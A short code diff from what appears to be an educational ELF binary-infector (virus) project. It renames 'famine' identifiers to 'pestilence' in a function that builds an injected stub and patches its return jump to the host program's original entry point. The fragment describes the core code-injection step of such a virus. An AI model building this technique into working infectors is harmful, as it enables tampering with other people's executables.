@@ -1,11 +1,11 @@
-#include "ft_famine.h"
+#include "ft_pestilence.h"
 
 // Build the injected stub in its own buffer and patch it for this binary.
 // Class-independent: the caller passes the assembled stub bytes (the 64-bit or
 // the 32-bit stub) via `stub`/`stub_len`. The payload is just the stub.
 // The only value unknown at assembly time is JMP_MKR, replaced here with the
 // rel32 displacement of the return jump to the original entry point.
-bool build_stub(t_famine *p, const unsigned char *stub, size_t stub_len)
+bool build_stub(t_pestilence *p, const unsigned char *stub, size_t stub_len)
 {
     p->payload_size = stub_len;
     p->payload      = ft_calloc(1, p->payload_size);
